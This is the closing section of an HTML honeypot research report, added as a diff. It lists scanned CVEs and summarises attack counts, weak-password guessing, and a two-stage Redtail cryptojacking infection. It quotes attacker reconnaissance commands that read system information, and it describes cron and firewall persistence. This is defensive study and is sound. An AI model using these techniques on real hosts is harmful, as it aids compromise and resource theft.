+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2019-11500">CVE-2019-11500</a></td>
+<td>2</td>
+<td>Dovecot and Pigeonhole mishandle '\0' in quoted strings, potentially causing out-of-bounds writes and remote code execution.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2024-3721">CVE-2024-3721</a></td>
+<td>2</td>
+<td>TBK DVR devices allow remote OS command injection via the mdb/mdc parameter in /device.rsp.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2024-4577">CVE-2024-4577</a> / <a href="https://www.cve.org/CVERecord?id=CVE-2002-0953">CVE-2002-0953</a></td>
+<td>2</td>
+<td><strong>CVE-2024-4577:</strong> PHP CGI argument injection vulnerability on Windows systems. <br> <strong>CVE-2002-0953:</strong> PHP application vulnerability allowing remote arbitrary PHP code execution via improperly handled parameters.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2024-4577">CVE-2024-4577</a></td>
+<td>2</td>
+<td>PHP CGI argument injection vulnerability on Windows systems.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2005-4050">CVE-2005-4050</a></td>
+<td>1</td>
+<td>Buffer overflow vulnerability in Multi-Tech MultiVOIP devices allowing remote code execution.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2006-2369">CVE-2006-2369</a></td>
+<td>1</td>
+<td>RealVNC-based systems may allow remote authentication bypass due to acceptance of insecure security types.</td>
+</tr>
+<tr>
+<td><a href="https://www.cve.org/CVERecord?id=CVE-2017-3506">CVE-2017-3506</a> / <a href="https://www.cve.org/CVERecord?id=CVE-2017-3606">CVE-2017-3606</a></td>
+<td>1</td>
+<td><strong>CVE-2017-3506:</strong> Oracle WebLogic Server may allow unauthenticated remote access leading to unauthorized modification or disclosure of application data. <br> <strong>CVE-2017-3606:</strong> A local interaction‑dependent vulnerability in Oracle Berkeley DB that can lead to full Data Store compromise.</td>
+</tr>
+</tbody>
+</table></div>
+<p>The analysis of CVE entries shows that vulnerabilities are still being scanned widely and automatically including those published between 1999 and 2002. Most observed attacks targeted older vulnerabilities, particularly in SNMP services, but targeted attempts were also made against more modern systems which indicates that attackers use systematic and automated scanning methods covering both the oldest and the most recent known vulnerabilities. </p>
+<p>This pattern strongly indicates the use of automated mass-scanning where attackers or botnets run large CVE signature lists against any reachable IP address. The fact that the honeypot was online only for a short period of time further supports the idea that attackers target any IP they can find.</p>
+</section>
+<section class="content-section" id="summary">
+<h2>Summary</h2>
+
+<h3>Attack Distribution</h3>
+<p>In this project I collected and analysed 11363 attack events from a multi-honeypot deployment over a 10-hour period. The attacks were distributed across the deployed honeypots with Honeytrap, Cowrie and Dionaea receiving the majority of events (~96%).</p>
+<h3>Credential Analysis</h3>
+<p>Analysis of login attempts on the Cowrie honeypot revealed that attackers primarily attempted common usernames and simple publicly known passwords. The top usernames (admin, root) and passwords (123456, password) matched widely used public wordlists. Only a small fraction of attempts involved unique or complex credentials.</p>
+<h3>Attacker Behavior</h3>
+<p>Attacker activity included extensive reconnaissance, removal of competing cryptominers and deployment of malicious files. Commands such as uname -a and cat /proc/cpuinfo show that attackers collected system and network information to identify vulnerable targets and assess mining suitability. Download and execution of multiple malicious binaries were fully automated, often with fallback methods to ensure at least one payload executed.</p>
+<h3>Malware Analysis</h3>
+<p>Malware observed followed a two-stage process: the clean.sh shell script removed competing miners followed by execution of the Redtail cryptojacking malware. Redtail exploited system resources for cryptocurrency mining, established persistence through cron jobs, firewall rule modifications and obfuscated its code to evade detection.</p>
+<h3>Common Vulnerabilities and Exposures Analysis</h3>
+<p>The most frequently targeted vulnerabilities were older SNMP and system-specific flaws though some modern vulnerabilities were also scanned. Automated mass-scanning across both old and new CVEs indicates that attackers or botnets target any reachable IP address.</p>
+<h3>Conclusions</h3>
+<p>The honeypot deployment proved to be an effective tool for gathering detailed information on attacker behavior, methods and malware deployment. During the brief ten-hour observation period the system experienced a substantial number of attacks demonstrating that publicly accessible systems quickly attract automated scanning and exploitation attempts.</p>
+<p>Analysis revealed that attackers relied on default usernames and weak passwords underscoring the critical importance of enforcing strong, non-default credentials for system protection. Brief exposure of a poorly secured system was sufficient to enable malware installation such as cryptominers which highlighted the speed and efficiency of automated attack campaigns.</p>
+<p>The malware deployment occurred in two stages. First, any competing malware was identified and removed to ensure the attacker's malware could operate without interference. Then, the attacker's malware was installed and activated. This process highlights the competitive nature of attackers competing for limited system resources and supports the observation that publicly accessible systems quickly attract automated scanning and exploitation attempts as attackers seek to dominate vulnerable environments.</p>
+<p>The vulnerabilities observed in the honeypot highlight the importance of continuous system maintenance and updates. While most attacks targeted older vulnerabilities some more recent vulnerabilities were used that allowed critical actions such as remote code execution, privilege escalation and authentication bypass. This underscores the need for regular patching and proactive security practices.</p>
+<p>Overall, the project shows that even short-term exposure of unprotected systems can lead to rapid compromise underlining the need for strong credentials, timely updates and continuous system monitoring.</p>
+</section>
+  </main>
+
+  <footer>© 2026 Cynglchf</footer>
+</body>
+</html>
